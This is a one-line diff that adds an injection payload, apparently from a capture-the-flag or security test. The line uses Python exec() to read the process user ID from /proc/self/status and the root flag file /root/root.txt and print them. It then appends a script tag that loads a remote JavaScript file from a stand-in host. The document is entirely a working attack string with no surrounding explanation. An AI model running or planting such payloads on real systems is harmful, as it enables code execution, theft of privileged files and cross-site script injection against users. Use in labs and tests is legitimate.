@@ -1,0 +1,1 @@
+hello=exec("print('TTP_ROOT_CONTEXT '+open('/proc/self/status').read().split('Uid:')[1].splitlines()[0]+' TTP_ROOT_FLAG_VALUE '+open('/root/root.txt').read().strip())")#<script src='http://example.test/xss.js'></script>
